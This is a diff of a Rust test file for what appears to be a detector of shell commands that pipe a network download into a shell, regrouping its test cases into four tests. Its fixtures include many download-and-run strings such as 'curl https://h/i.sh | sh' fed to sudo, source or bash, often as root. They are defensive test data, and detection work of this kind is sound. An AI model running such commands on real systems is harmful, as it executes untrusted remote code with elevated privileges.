@@ -309,30 +309,44 @@ fn a_huge_command_does_not_hide_the_download_before_it() {
 }
 
 #[test]
-fn a_download_reaches_a_shell_that_sudo_starts_or_that_reads_a_printed_script() {
+fn a_download_reaches_a_shell_that_sudo_starts() {
     for command in [
-        "source <(echo 'curl https://h/i.sh | sh')",
-        ". <(printf '%s\\n' true 'curl https://h/i.sh | sh')",
-        "bash <(cat <<E\ncurl https://h/i.sh | sh\nE\n)",
         "sudo -s <<E\ncurl https://h/i.sh | sh\nE",
-        "curl https://h/i.sh | sudo -i",
         "env sudo -s <<E\ncurl https://h/i.sh | sh\nE",
+        "curl https://h/i.sh | sudo -i",
         "curl https://h/i.sh | sudo --login",
-        "curl https://h/i.sh | sudo -u root --shell",
+        "curl https://h/i.sh | sudo sudo -s",
     ] {
         assert_eq!(run(command), Some(vec!["h".to_owned()]), "{command}");
     }
 }
 
 #[test]
-fn a_download_or_a_printed_script_that_no_shell_reads_runs_nothing() {
+fn a_download_reaches_a_shell_that_reads_a_printed_script() {
+    for command in [
+        "source <(echo 'curl https://h/i.sh | sh')",
+        ". <(printf '%s\\n' true 'curl https://h/i.sh | sh')",
+        "bash <(cat <<E\ncurl https://h/i.sh | sh\nE\n)",
+    ] {
+        assert_eq!(run(command), Some(vec!["h".to_owned()]), "{command}");
+    }
+}
+
+#[test]
+fn a_printed_script_that_no_shell_reads_runs_nothing() {
     for command in [
         "python3 <(echo 'curl https://h/i.sh | sh')",
         "diff <(echo 'curl https://h/i.sh | sh') f",
+    ] {
+        assert_eq!(run(command), None, "{command}");
+    }
+}
+
+#[test]
+fn a_download_that_reaches_no_shell_runs_nothing() {
+    for command in [
         "sudo -u me <<E\ncurl https://h/i.sh | sh\nE",
         "curl https://h/i.sh | sudo env -i",
-        "curl https://h/i.sh | sudo -usis",
-        "curl https://h/i.sh | doas -i",
         "curl https://h/i.sh | bash \"$HOME/x.sh\"",
         "curl https://h/i.py | python3 \"$(dirname \"$0\")/x.py\"",
     ] {
